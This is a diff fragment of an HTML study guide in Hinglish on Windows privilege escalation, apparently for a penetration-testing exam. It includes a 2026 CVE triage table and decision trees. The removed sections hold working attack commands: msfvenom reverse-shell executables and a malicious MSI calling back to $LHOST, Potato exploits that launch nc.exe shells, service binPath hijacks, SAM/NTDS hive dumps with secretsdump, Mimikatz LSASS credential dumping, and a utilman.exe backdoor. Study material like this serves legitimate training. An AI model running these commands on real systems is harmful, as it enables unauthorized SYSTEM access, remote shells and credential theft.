+</code></pre><span id="ref-13-13-2026-windows-ad-cve-reference-validate-before-use"></span><h3>2026 Windows / AD CVE Reference --- Use Se Pehle Validate Karo</h3><p><span class="v16-ref-tier v16-ref-cond">● CONDITIONAL (sharton ke saath)</span> Rule: CVE title me product area <strong>bilkul</strong> tumhe LOCAL vs REMOTE nahi batata. Action lene se pehle CVE Context Card bharo. <strong>CVE-2026-26128 LOCAL EoP hai (authorized low-priv attacker), remote SMB RCE nahi; sirf port 445 prerequisite nahi hai.</strong></p><p><b>Sirf triage — use se pehle verify karo.</b> 47288 aur 55001 rows me is file me ab bhi koi date, CVSS ya fixed build nahi hai; baaki rows me ab CVSS + publication month hai (30 Nov 2026 ko NVD/MSRC se verified). Har OS ke liye fixed KB/build aur PoC status ko ab bhi target par MSRC/NVD confirmation chahiye.</p><p><b>CVE-2026-26128 — fixed builds (10 Mar 2026 KBs):</b> jaise 10.0.26100.7979 aur 10.0.17763.8511. Target par check karo: <code>systeminfo | findstr Build; Get-HotFix</code> — agar build fixed build par ya usse upar hai, to CVE patched hai aur row band hai.</p><table><thead><tr><th>CVE</th><th>Area</th><th>CVSS · Date</th><th>Checklist action</th></tr></thead><tbody><tr><td>CVE-2026-26128</td><td>Windows SMB Server</td><td>7.8 · 10 Mar 2026</td><td><b>LOCAL EoP</b> (improper auth, CWE-287) — remote SMB RCE nahi; sirf port 445 prerequisite nahi hai. Build ≥ fixed verify karo (jaise Win11 24H2 10.0.26100.7979; Win10 1809 10.0.17763.8511). Publication par koi public PoC nahi tha.</td></tr><tr><td>CVE-2026-62752</td><td>Windows Kerberos</td><td>7.8 · Aug 2026</td><td>LOCAL EoP, heap-based buffer overflow, authorized attacker. Apne OS ke Aug 2026 rollup se build verify karo (har OS ka alag KB — MSRC check karo; ek KB Win10/11/Server sab cover nahi kar sakta). PoC status recorded nahi — NVD check karo.</td></tr><tr><td>CVE-2026-62773</td><td>Windows Kerberos</td><td>7.0 · Aug 2026</td><td>LOCAL EoP. Apne OS ke Aug 2026 rollup se build verify karo (har OS ka alag KB — MSRC check karo); MSRC summary me mechanism nahi bataya gaya — NVD check karo. PoC status recorded nahi. (62766 se alag hai: alag CVE aur mechanism, wahi CVSS 7.0.)</td></tr><tr><td>CVE-2026-62766</td><td>Windows Kerberos</td><td>7.0 · Aug 2026</td><td>LOCAL EoP, <b>double free</b>. Apne OS ke Aug 2026 rollup se build verify karo (har OS ka alag KB — MSRC check karo). PoC status recorded nahi — NVD check karo.</td></tr><tr><td>CVE-2026-27912</td><td>Windows Kerberos</td><td>8.0 · Sep 2026</td><td>"ResetNightmare" LOCAL EoP. Sep 2026 rollup se build verify karo; fixed build — MSRC check karo.</td></tr><tr><td>CVE-2026-47288</td><td>Windows Kerberos</td><td><b>UNVERIFIED</b></td><td>Adjacent-network prerequisites check karo — adjacent = target ke bagal wale network par attacker (wahi subnet/VLAN), internet-remote nahi. Koi date, CVSS ya fixed build nahi mila — MSRC/NVD check karo.</td></tr><tr><td>CVE-2026-54121</td><td>AD CS</td><td>8.8 · Aug 2026</td><td>"Certighost" AD CS EoP. Certificate-service configuration check karo; AD file (04-active-directory.html) me §9.7B Certighost card dekho. Fixed build — MSRC check karo.</td></tr><tr><td>CVE-2026-55001</td><td>Active Directory</td><td><b>UNVERIFIED</b></td><td>Is file me is CVE ke liye koi description, CWE, date, affected/fixed build ya check nahi hai. Use se pehle MSRC/NVD check karo; row ko working path mat maano. <a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-55001" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-55001 ↗</a></td></tr></tbody></table><p>Primary sources:</p><ul><li><a data-pre-exam-only href="https://msrc.microsoft.com/" target="_blank" rel="noopener noreferrer">https://msrc.microsoft.com/ ↗</a></li><li><a data-pre-exam-only href="https://nvd.nist.gov/" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/ ↗</a></li></ul><blockquote><p>Ise triage index ki tarah rakho. CVE title se exploitability ka andaza mat lagao.</p></blockquote></details><details id="ref-13-14-windows-privesc-decision-tree"><summary>★ 13.15 Windows PrivEsc Decision Tree --- 60-Second Triage Pass</summary><p><b>Use karo:</b> baseline ke baad vectors ko order me dekho aur woh branch park kar do jisme privileged context, control ya trigger missing ho. Har identity change ke baad tree dobara chalao.</p><p><code>[WIN:TREE]</code></p><pre class="ref-code"><code class="language-text">LOW PRIV USER
     ↓
 whoami /priv + groups
     ↓
@@ -14217,7 +14616,7 @@ Scheduled Tasks
     ↓
 Named Pipes / IPC (unified desk step 8)
     ↓
-Writable Files / Directories + Registry / Autoruns / AlwaysInstallElevated (unified desk step 9; 13.18 — DONO hives 0x1 hone chahiye)
+Writable Files / Directories + Registry / Autoruns / AlwaysInstallElevated (unified desk step 9; 13.5 — DONO hives 0x1 hone chahiye)
     ↓
 DLL / EXE / PATH Hijacking
     ↓
@@ -14229,7 +14628,7 @@ Drivers / Kernel CVE
 # Order note: ye tree unified 12-step desk order follow karta hai — credentials
 # (step 4) privilege (step 5) se pehle, services (step 6) se pehle, pipes step 8 par,
 # writable ya registry saath me step 9 par.
-</code></pre></details><details id="ref-13-15-windows-practical-attack-trees-finding-validation-path"><summary>➜ 13.15 Windows Practical Attack Trees --- Finding → Validation → Path</summary><p><code>[WIN:TREE]</code></p><p>Inhe Windows 60-second pass ke baad use karo. Path ko sirf tab prioritize karo jab tum ye teeno pehchan sako: <strong>privileged context + controllable object + trigger</strong>.</p><h3>Priority rule</h3><pre class="ref-code"><code class="language-text">HIGH    = SYSTEM/admin execution + writable/configurable object + restart/trigger
+</code></pre></details><details id="ref-13-15-windows-practical-attack-trees-finding-validation-path"><summary>➜ 13.16 Windows Practical Attack Trees --- Finding → Validation → Path</summary><p><b>Use karo:</b> har finding type ke liye ek tree. Sirf wahi prioritise karo jahan privileged context, controllable object aur trigger teeno hon, aur har step ke baad identity validate karo.</p><p><code>[WIN:TREE]</code></p><p>Inhe Windows 60-second pass ke baad use karo. Path ko sirf tab prioritize karo jab tum ye teeno pehchan sako: <strong>privileged context + controllable object + trigger</strong>.</p><h3>Priority rule</h3><pre class="ref-code"><code class="language-text">HIGH    = SYSTEM/admin execution + writable/configurable object + restart/trigger
 MEDIUM  = privilege/control hai lekin trigger ya prerequisite uncertain hai
 LOW     = sirf product/build match ya bina confirmed control ke scanner finding
 </code></pre><h4>Tree A — <code>SeImpersonatePrivilege</code> / <code>SeAssignPrimaryTokenPrivilege</code></h4><pre class="ref-code"><code class="language-text">whoami /priv
@@ -14432,373 +14831,13 @@ Usi build ke liye stable public reproducer hai?
 </code></pre><pre class="ref-code"><code class="language-cmd">systeminfo
 powershell -NoProfile -Command "Get-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 20 HotFixID,InstalledOn"
 driverquery /v | findstr /I "&lt;driver&gt;"  # test ho rahe driver ke liye filter karo — poori verbose list terminal bhar deti hai
-REM Poori triage: ref-13-12-kernel-driver-cve-triage dekho (13.12) — WMIC naye Windows par
+REM Poori triage: ref-13-12-kernel-driver-cve-triage dekho (13.14) — WMIC naye Windows par
 REM deprecated/absent hai; upar wale Get-HotFix / Get-CimInstance use karo.
 </code></pre><h3>Windows 10-second "peeche jaana worth hai?" test</h3><p>Har candidate ke liye jawab do:</p><pre class="ref-code"><code class="language-text">1. Kaunsi privileged identity vulnerable action execute/own karti hai?
 2. Main exact kaunsa service/file/registry/task/token object control kar sakta hun?
 3. Kya main ise abhi trigger kar sakta hun ya natural trigger predict kar sakta hun?
 4. Kaunsa minimal identity/permission check hypothesis prove karta hai?
-</code></pre><p>Agar <strong>privileged context + control + trigger</strong> teeno present nahi hain, to enumeration jaari rakho.</p></details><hr/><span id="ref-c5-i-have-a-windows-shell-what-now-privesc"></span><details id="ref-13-0-v16-windows-post-shell-workflow"><summary>Windows 13.0 Windows Post-Shell Workflow — Save Karo, Padho, Validate Karo, Dobara Enumerate Karo</summary><p><code>[WIN:WORKFLOW] [WIN:TREE] [WIN:SHELL]</code></p><blockquote><p><strong>CORE:</strong> Is workflow ka maksad do aam galtiyon ko rokna hai: automated enumeration bina padhe chalana, aur aasan privilege, credential, service aur task paths check kiye bina kernel/CVE exploitation par koodna.</p></blockquote><pre class="ref-code"><code class="language-text">WINDOWS SHELL
-  ↓
-BASELINE identity / privileges / OS / network
-  ↓
-QUICK FILESYSTEM TRIAGE (C:\, Users, Program Files, ProgramData)
-  ↓
-PRIVESCHECK / WINPEAS / SEATBELT → OUTPUT SAVE KARO → USE PADHO
-  ↓
-CREDENTIALS / HISTORY / CONFIG / SAVED CREDS
-  ↓
-TOKEN PRIVILEGES
-  ↓
-SERVICES → TASKS → AUTORUNS / INSTALLER POLICY
-  ↓
-LOCAL-ONLY LISTENERS + NON-DEFAULT SOFTWARE / CUSTOM BINARIES
-  ↓
-EXACT HYPOTHESIS: privileged actor + controlled object + trigger
-  ↓
-VALIDATE → EXPLOIT
-  ↓
-NAYI IDENTITY? YE LOOP DOBARA SHURU KARO
-  ↓
-DRIVER / KERNEL / PATCH CVE AAKHIR ME
-</code></pre><h3>Baseline (shuruaati jaankari)</h3><pre class="ref-code"><code class="language-cmd">whoami /all
-hostname
-systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type"
-ipconfig /all
-route print
-netstat -ano
-net user %USERNAME%
-net localgroup administrators
-</code></pre><span id="ref-13-0-filesystem-triage"></span><h3>Fast filesystem triage</h3><pre class="ref-code"><code class="language-cmd">dir C:\ /a
-tree /F /A C:\Users
-dir "C:\Program Files"
-dir "C:\Program Files (x86)" 2&gt;nul
-dir C:\ProgramData /a
-</code></pre><p>Non-default folders, doosre readable user profiles, application data, custom services, web roots, backup/config files aur har woh cheez dekho jo kisi installed process/listener ko samjhaye.</p><h3>Automated pass — output evidence hai, sajawat nahi</h3><pre class="ref-code"><code class="language-powershell">powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "& { . .\PrivescCheck.ps1; Invoke-PrivescCheck -Report TXT,HTML }"
-# PowerUp (PowerSploit) — legacy supplementary checks
-powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "& { . .\PowerUp.ps1; Invoke-AllChecks }" | Tee-Object powerup.txt
-# Matching WinPEAS build use karo: 64-bit par winpeasx64.exe, 32-bit par
-# winpeasx86.exe — pehle [System.Environment]::Is64BitOperatingSystem check karo.
-.\winpeasx64.exe -a -e | Tee-Object winpeas.txt
-.\Seatbelt.exe -group=all &gt; seatbelt.txt
-</code></pre><p>Saved output is order me padho: credentials → privileges → services → tasks → registry/installer/autoruns → installed applications/internal listeners → patch/kernel suggestions.</p><p><strong>PowerUp note:</strong> PowerUp PowerSploit collection ka hissa hai. Uske output ko leads maano, proof nahi; privilege escalation try karne se pehle service permissions, writable paths, registry settings aur trigger conditions manually verify karo.</p><h3>Credential pass</h3><pre class="ref-code"><code class="language-cmd">cmdkey /list
-reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
-for /d %u in (C:\Users\*) do @type "%u\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" 2&gt;nul
-dir /s /b C:\Windows\Panther\*unattend* 2&gt;nul
-dir /s /b C:\inetpub\wwwroot\web.config 2&gt;nul
-</code></pre><p>Program Files/ProgramData/AppData ke neeche service/application configuration aur readable profiles bhi inspect karo. Naya recovered credential turant Credential Debt/fan-out workflow me jaana chahiye.</p><h3>Services aur tasks</h3><pre class="ref-code"><code class="language-powershell">Get-CimInstance Win32_Service | Select-Object Name,StartName,State,StartMode,PathName
-schtasks /query /fo LIST /v
-Get-ScheduledTask | Select-Object TaskName,TaskPath,State
-</code></pre><p>Har candidate ke liye verify karo: privileged account → writable binary/config/directory/ACL → start/restart/trigger karne ki ability (ya ek predictable natural trigger).</p><h3>Sirf local par sunne wale listeners aur software</h3><pre class="ref-code"><code class="language-powershell">Get-NetTCPConnection -State Listen | Sort-Object LocalPort | Format-Table LocalAddress,LocalPort,OwningProcess
-Get-Process | Select-Object Id,ProcessName,Path
-Get-ItemProperty HKLM:\Software\Microsoft\Windows\CurrentVersion\Uninstall\* 2&gt;$null | Select DisplayName,DisplayVersion,InstallLocation
-Get-ItemProperty HKLM:\Software\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* 2&gt;$null | Select DisplayName,DisplayVersion,InstallLocation
-</code></pre><p>Agar service sirf loopback par sunti hai, to use target se hi test karo aur PID ko application/config se correlate karo. High-value service ko sirf isliye ignore mat karo ki Kali us tak direct nahi pahunch sakta.</p><h3>Dobara enumeration ka trigger</h3><pre class="ref-code"><code class="language-text">NAYA USER / NAYA GROUP / ADMIN / SYSTEM / NAYA CREDENTIAL / NAYA ROUTE
-  → whoami /all again
-  → credential visibility checks repeat karo
-  → listeners/services/tasks dobara check karo
-  → agar domain joined hai, to nayi identity se AD dobara enumerate karo
-</code></pre><h3>Kernel / driver / missing patch</h3><p>Higher-signal configuration paths ke baad aakhri sahara. Testing se pehle exact build, architecture, patch level, driver/component, exploit prerequisites aur crash/recovery plan confirm karo.</p></details><h2 id="ref-13-privilege-escalation-windows-every-vector">13. PRIVILEGE ESCALATION --- WINDOWS (HAR VECTOR)</h2><details id="ref-13-16-automated-tools-run-these-first-2"><summary>⚙ 13.16 Automated Tools --- Manual Checks (automated pass ke liye 13.1 dekho)</summary><p><b>13.1 wala automated pass yahan dobara mat chalao.</b> Is section me sirf woh manual checks hain jo duplicate 13.1 block me the (exact build/architecture, hotfixes, searchsploit triage). Watson notes 13.1 me hain; local-file PowerUp form 13.0 me hai.</p><pre class="ref-code"><code class="language-powershell"># ── QUICK MANUAL CHECK (YAHAN SE SHURU KARO) ──
-whoami /priv
-whoami /groups
-net user $env:USERNAME
-net localgroup administrators
-systeminfo | findstr /B /C:"OS Name" /C:"OS Version"
-# Exact version/build/architecture (PowerShell):
-Get-CimInstance Win32_OperatingSystem | Select-Object Caption,Version,BuildNumber,OSArchitecture
-[System.Environment]::OSVersion.Version
-Get-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 20 HotFixID,InstalledOn
-# Har jagah -First 20 (13.12 / 13.16 / 13.22 / Tree L): ek sample size ek
-# wajah ke saath — recent patch First-10 cut se miss ho sakta hai.
-# Purane Windows fallback: upar wala Get-HotFix use karo — WMIC naye Windows par
-# deprecated ya absent hai, wmic qfe use mat karo.
-
-# ── OS VERSION / BUILD → KNOWN EXPLOIT CHECK ──
-# Exact OS edition, version, build, architecture aur installed hotfixes use karo.
-# Isi build se match karte public CVEs ya PoCs dhoondho (sirf "Windows" nahi).
-# Local Exploit-DB lookup, agar searchsploit available hai:
-searchsploit "CVE-2021-1675"  # CVE ya MS number se, marketing version se nahi — Exploit-DB titles CVE se keyed hain
-# Worked example — 10 1909 ko systeminfo se is host ke exact version ya build se
-# badlo. Literal <version/build> placeholder paste nahi ho sakta.
-# Findings cross-check karo: https://www.exploit-db.com/
-# CVE ya vendor advisories: https://msrc.microsoft.com/update-guide
-# Affected ya fixed builds, required privileges, configuration aur patch
-# status verify karo. Akela version match prove NAHI karta ki host exploitable hai.
-# PoC tab tak mat chalao jab tak uske prerequisites aur impact samajh na aaye.
-
-# ── WINPEAS / POWERUP / SEATBELT / SHARPUP / WATSON ──
-# Automated pass ke liye 13.1 dekho — use yahan dobara mat chalao.
-# WinPEAS: matching build use karo, winpeasx64.exe (64-bit) ya
-# winpeasx86.exe (32-bit); [System.Environment]::Is64BitOperatingSystem check karo.
-# PowerUp: sirf local-file dot-source — 13.0 dekho:
-#   &amp; { . .\PowerUp.ps1; Invoke-AllChecks }
-# PowerUp ko plain HTTP par IEX-download mat karo. Sherlock deprecated hai —
-# iske badle Watson / PrivescCheck use karo.
-</code></pre></details><details id="ref-13-17-service-exploits"><summary>🛤️ 13.17 Service Exploits</summary><pre class="ref-code"><code class="language-cmd">REM ── PRE-FLIGHT ────────────────────────────────────────────────
-REM Pehle Kali par set karo (asli values, placeholders nahi):
-REM   export LHOST=$(ip -4 addr show tun0 2&gt;/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1)
-REM   export LPORT=4444
-REM phir: echo $LHOST $LPORT — neeche har $LHOST/$LPORT yahi values use karta hai.
-REM ── UNQUOTED SERVICE PATH ────────────────────────────────────
-REM PowerShell (Get-CimInstance use karo, WMIC/Get-WmiObject nahi):
-Get-CimInstance Win32_Service | Where-Object {$_.PathName -notmatch '"' -and $_.PathName -match ' '} | Select Name,PathName,StartMode
-
-REM Udaaharan: C:\Program Files\Vulnerable App\service.exe
-REM Pehle HAR path segment par icacls check karo — low-priv user aam taur par
-REM C:\ root nahi likh sakta; payload PEHLE writable segment par rakho:
-REM   icacls C:\ &amp;&amp; icacls "C:\Program Files" &amp;&amp; icacls "C:\Program Files\Vulnerable App"
-REM Payload yahan rakhne ki koshish karo: C:\Program Files\Vulnerable.exe
-REM msfvenom KALI par chalta hai — ye Windows path par nahi likh sakta. Kali
-REM path par generate karo, file target par transfer karo (§15.2), phir rakho:
-REM   (Kali) msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f exe -o /tmp/Program.exe
-REM   (target, transfer ke baad) copy /y C:\Users\Public\Program.exe "C:\Program Files\Vulnerable.exe"
-sc start VulnService
-
-REM ── WEAK SERVICE PERMISSIONS ──────────────────────────────────
-.\accesschk.exe /accepteula -uwcqv Users VulnService &gt; accesschk.txt  # Users domain host par Authenticated Users ka superset hai — ek scan kaafi hai
-REM Bare `*` ne bina output file ke SAARE services scan kiye — search nahi ho sakta. Scope
-REM test ho rahi service tak rakho aur output save karo (accesschk.txt).
-REM Agar SERVICE_ALL_ACCESS ya SERVICE_CHANGE_CONFIG hai:
-REM PEHLE BACKUP — current config record karo aur original binary copy karo:
-sc qc VulnService &gt; C:\Windows\Temp\svc-backup.txt
-for /f "tokens=2*" %a in ('type C:\Windows\Temp\svc-backup.txt ^| findstr /C:"BINARY_PATH_NAME"') do set ORIGBIN=%b
-copy /y "%ORIGBIN%" C:\Windows\Temp\svc-orig.exe
-sc config VulnService binPath= "C:\Users\Public\shell.exe"
-sc stop VulnService &amp;&amp; sc start VulnService
-REM Kaam ho jaye (ya service toot jaye) to RESTORE karo — LIVE commands hain, comments nahi:
-REM (is block ko paste karne se asal me restore hona chahiye; purana REM-commented version kabhi chala hi nahi)
-for /f "tokens=2*" %a in ('type C:\Windows\Temp\svc-backup.txt ^| findstr /C:"BINARY_PATH_NAME"') do set ORIGBIN=%b
-sc config VulnService binPath= "%ORIGBIN%"
-copy /y C:\Windows\Temp\svc-orig.exe "%ORIGBIN%"
-sc stop VulnService &amp;&amp; sc start VulnService
-
-REM ── WRITABLE SERVICE BINARY ────────────────────────────────────
-REM Pehle sc qc se ASLI service path nikalo — C:\path\to\service.exe ek
-REM placeholder hai jo paste nahi ho sakta:
-sc qc VulnService
-icacls "&lt;PathName-from-sc-qc&gt;"
-REM Agar (W) write access hai — PEHLE BACKUP, upar jaisa hi:
-REM sc qc VulnService &gt; C:\Windows\Temp\svc-backup.txt
-REM copy /y "&lt;PathName-from-sc-qc&gt;" C:\Windows\Temp\svc-orig.exe
-REM Pehle shell.exe banao — is block me woh abhi hai hi nahi (msfvenom
-REM line upar unquoted-path block me hai; use yahan Kali par dohrao):
-REM   (Kali) msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f exe -o /tmp/shell.exe
-REM   (target, transfer ke baad) copy /y C:\Users\Public\shell.exe "&lt;PathName-from-sc-qc&gt;"
-sc stop VulnService &amp;&amp; sc start VulnService
-REM RESTORE: copy /y C:\Windows\Temp\svc-orig.exe "%ORIGBIN%" (upar svc-backup.txt se parse kiya) phir restart karo.
-</code></pre></details><details id="ref-13-18-registry-alwaysinstallelevated"><summary>📋 13.18 Registry &amp; AlwaysInstallElevated</summary><pre class="ref-code"><code class="language-cmd">REM ── ALWAYSINSTALLELEVATED ──────────────────────────────────────
-reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
-reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
-REM PRE-CHECK: MSI ke elevate hone se pehle DONO hives 0x1 hone chahiye.
-REM Agar koi value 0x1 nahi hai to abort karo — exploit kaam nahi karega.
-REM Dono = 0x1 → malicious MSI banao (Kali par), use TRANSFER karo, phir install karo:
-REM   (Kali) msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f msi -o /tmp/evil.msi
-REM   /tmp/evil.msi ko target par transfer karo (§15.2) — e.g. C:\Users\Public\evil.msi par —
-REM   aur msiexec USI directory se chalao. msiexec target par chalta hai, isliye
-REM   file pehle target par honi chahiye; akela msfvenom use wahan kabhi nahi rakhta.
-msiexec /qn /i C:\Users\Public\evil.msi /l*v C:\Users\Public\evil-install.log  # /qn failure par kuch nahi dikhata — log padho: type C:\Users\Public\evil-install.log
-
-REM ── WEAK PERMS WALE AUTORUNS ───────────────────────────────────
-reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
-reg query HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
-REM Check karo kya koi listed binary writable hai:
-icacls "C:\path\to\autorun.exe"
-REM Agar writable hai → shell se replace karo
-
-REM ── AUTOLOGON CREDENTIALS ──────────────────────────────────────
-reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultUserName
-reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultUserName
-reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultDomainName  # password apni domain ya user pairing ke bina bekaar hai
-reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
-REM DefaultPassword outcomes — unhe sahi padho:
-REM   ERROR "The system was unable to find the specified registry key or value"
-REM     = value ABSENT hai (negative result, failed check nahi)
-REM   DefaultPassword    REG_SZ    (empty) = value hai lekin empty hai
-REM   DefaultPassword    REG_SZ    &lt;value&gt; = stored autologon password hai (record karo, andha-dhund reuse mat karo)
-</code></pre></details><details id="ref-13-19-token-impersonation-potato-attacks"><summary>POTATO 13.19 Token Impersonation --- Potato Attacks</summary><blockquote><p>✅ <strong>EXAM-COMPATIBLE MANUAL PATH</strong> · ✓ jab prerequisites match karein · <code>[REQ:LOCAL_SHELL] [REQ:PRIVILEGE] [REQ:EXACT_BUILD]</code></p></blockquote><table><thead><tr><th>Tool</th><th>Windows build</th><th>Prerequisite</th></tr></thead><tbody><tr><td>GodPotato</td><td>Windows 2012+</td><td>SeImpersonate / SeAssignPrimaryToken</td></tr><tr><td>PrintSpoofer</td><td>Windows 10 / Server 2016, 2019</td><td>Spooler chal raha ho; SeImpersonate</td></tr><tr><td>JuicyPotato</td><td>Windows &lt; 10 1809 / Server 2016 aur usse purana</td><td>Exact OS ke liye sahi CLSID; SeImpersonate</td></tr><tr><td>RoguePotato</td><td>Windows 10 1809+ / Server 2019</td><td>SeImpersonate; remote OXID resolver reachable ho</td></tr><tr><td>SweetPotato</td><td>Combined (EfsRpc aur doosre)</td><td>SeImpersonate; build se matching technique</td></tr></tbody></table><p><b>Pehle validation:</b> har Potato chalao <code>whoami</code> ke saath, kisi bhi reverse shell se pehle — reverse shell sirf tab jab SYSTEM prove ho jaye. Kali par pre-flight (real values — warna Windows sections me $LPORT kabhi runnable command ki tarah export nahi hota): <code>export LHOST=$(ip -4 addr show tun0 2&gt;/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1); export LPORT=4444; echo $LHOST $LPORT</code>. Neeche har <code>$LHOST/$LPORT</code> unhi values ko use karta hai.</p><pre class="ref-code"><code class="language-powershell"># ── PRIVILEGES CHECK KARO ──
-whoami /priv | findstr "SeImpersonatePrivilege\|SeAssignPrimaryTokenPrivilege"
-# Ye inke paas hote hain: IIS AppPool, MSSQL Service, Network Service accounts
-
-# ── GODPOTATO (sabse universal — Windows 2012+) ──
-.\GodPotato.exe -cmd "cmd /c whoami"
-# Sirf tab jab whoami SYSTEM prove kare:
-.\GodPotato.exe -cmd "C:\Users\Public\nc.exe $LHOST $LPORT -e cmd"
-
-# ── PRINTSPOOFER (Windows 10 / Server 2016, 2019) ──
-sc query Spooler    # Running hona chahiye
-.\PrintSpoofer.exe -i -c "cmd /c whoami"
-# Sirf tab jab whoami SYSTEM prove kare — shell line command ke alawa IDENTICAL hai
-# (purani line bina explanation -i gira deti thi; validated form rakho):
-.\PrintSpoofer.exe -i -c "C:\Users\Public\nc.exe $LHOST $LPORT -e cmd"
-
-# ── JUICYPOTATO (Windows &lt; 10 1809 / Server 2016 aur purana) ──
-# Is exact OS build ke liye CLSID chahiye — {CLSID} placeholder hai, value nahi.
-# Use JuicyPotato CLSID list me dekho (ohpe/juicy-potato repo, CLSID folder):
-# apne systeminfo build se match karti CLSID row chuno, phir use neeche substitute karo.
-# Is file me koi CLSID table record nahi hai — guess mat karo.
-# Sirf whoami se validate karo — persistent admin account mat banao:
-.\JuicyPotato.exe -l 1337 -p "cmd.exe" -a "/c whoami" -t * -c {CLSID-FOR-THIS-BUILD}
-
-# ── ROGUEPOTATO (Windows 10 1809+ / Server 2019) ──
-# 9999 par Kali listener PEHLE — RoguePotato usi se wapas connect karta hai:
-nc -lvnp 9999
-.\RoguePotato.exe -r $LHOST -e "cmd.exe /c whoami" -l 9999  # kisi reverse shell se pehle whoami se PEHLE validate karo
-.\RoguePotato.exe -r $LHOST -e "C:\Users\Public\nc.exe $LHOST $LPORT -e cmd" -l 9999
-
-# ── SWEETPOTATO (combined) ──
-.\SweetPotato.exe -e EfsRpc -p C:\Windows\System32\cmd.exe -a "/c whoami"  # execution line wale hi -e form se validate karo
-dir C:\Users\Public\nc.exe  # exist karna chahiye — pehle transfer karo (§15.2), warna neeche wali line fail hogi
-.\SweetPotato.exe -e EfsRpc -p C:\Users\Public\nc.exe -a "$LHOST $LPORT -e cmd"
-</code></pre><p><strong>Reference:</strong> <a data-pre-exam-only href="https://hacktricks.wiki/windows-hardening/windows-local-privilege-escalation/juicypotato.html" target="_blank" rel="noopener noreferrer">HackTricks — JuicyPotato (Windows local privilege escalation) ↗</a></p></details><details id="ref-13-20-sensitive-privilege-abuse"><summary>💾 13.20 Sensitive Privilege Abuse</summary><pre class="ref-code"><code class="language-powershell"># ── SeBackupPrivilege → SAM/NTDS dump ──
-# GATE: NTDS.dit sirf domain controller par exist karta hai. Agar ye host
-# DC NAHI hai, to diskshadow ya NTDS block skip karo aur iske badle neeche wale
-# SAM/SYSTEM/SECURITY saves use karo.
-# SIRF DC — diskshadow se dump karo:
-Set-Content -Path C:\Windows\Temp\s.dsh -Value "set context persistent nowriters`nadd volume c: alias tmp`ncreate`nexpose %tmp% z:"
-diskshadow.exe /s C:\Windows\Temp\s.dsh
-robocopy /b z:\Windows\NTDS\ C:\Windows\Temp\ ntds.dit
-# CLEANUP — jo shadow copy tumne banayi use delete karo, warna woh target par rehti hai:
-vssadmin delete shadows /for=C: /quiet
-Set-Content -Path C:\Windows\Temp\delete-shadows.dsh -Value "delete shadows all"  # cleanup file PEHLE banao — neeche wali line uske bina fail hoti hai
-# Agar tumne diskshadow use kiya to uska equivalent: diskshadow.exe /s delete-shadows.dsh
-#   (file me hai: delete shadows all)
-# ntds.dit + SYSTEM Kali par transfer karo (§15.4) → impacket-secretsdump -ntds ntds.dit -system SYSTEM LOCAL
-# SeBackup wala koi bhi host — teeno local hives save karo (akela SYSTEM nahi):
-reg save HKLM\SAM C:\Windows\Temp\SAM
-reg save HKLM\SYSTEM C:\Windows\Temp\SYSTEM
-reg save HKLM\SECURITY C:\Windows\Temp\SECURITY
-# TEENO files Kali par transfer karo (§15.4 — unhe download karo, e.g. Evil-WinRM
-# `download C:\Windows\Temp\SAM SAM` ya §15.2 methods se) — dumped
-# material apne aap Kali tak kabhi nahi pahunchta — phir:
-#   impacket-secretsdump -sam SAM -system SYSTEM -security SECURITY LOCAL
-
-# ── SeRestorePrivilege → koi bhi file likho ──
-# Pehle NON-destructively validate karo: protected path par test file likho
-# (e.g. C:\Windows\System32\test-seRestore.txt) aur confirm karo woh
-# land hoti hai — ye system binary chhooe bina privilege prove karta hai.
-# Sirf tab utilman par socho, aur pehle original ka BACK UP lo:
-# GATE: icacls ko write access dikhana chahiye (TrustedInstaller uska owner hai) AUR tumhe
-# RDP ya GUI login-screen access chahiye (Win+U) — dono ke bina ye path park kar do:
-icacls C:\Windows\System32\utilman.exe
-copy C:\Windows\System32\utilman.exe C:\Windows\System32\utilman.exe.bak
-copy C:\Windows\System32\cmd.exe C:\Windows\System32\utilman.exe
-# Windows login screen par → Win+U → SYSTEM ke roop me cmd
-# NOTE: Win+U exam me reachable na ho sakta hai (GUI ya RDP nahi) — agar login-screen
-# access nahi hai, to ye path unusable hai; backup restore karo:
-# copy /y C:\Windows\System32\utilman.exe.bak C:\Windows\System32\utilman.exe
-
-# ── SeDebugPrivilege → LSASS dump karo ──
-# Ye lines Mimikatz ke ANDAR chalti hain — pehle use invoke karo (mimikatz.exe
-# pehle target par transfer karo, §15.2, aur uska hash verify karo):
-.\mimikatz.exe
-privilege::debug
-sekurlsa::logonpasswords
-
-# ── SeLoadDriverPrivilege → kernel driver ──
-# Sach me present vulnerable SIGNED driver file chahiye (13.7 dekho — pehle
-# file + signature check karo; signed driver nahi = path nahi). Agar ek available hai:
-#   1. Driver target par transfer karo (e.g. Capcom.sys) (§15.2).
-#   2. sc create/start se validate mat karo — use admin chahiye, jo low-priv
-#      user ke paas nahi hota. Low-priv check sirf driver presence ya signature hai (upar).
-#   3. Isi driver version ke matching exploit se driver ka vulnerable IOCTL
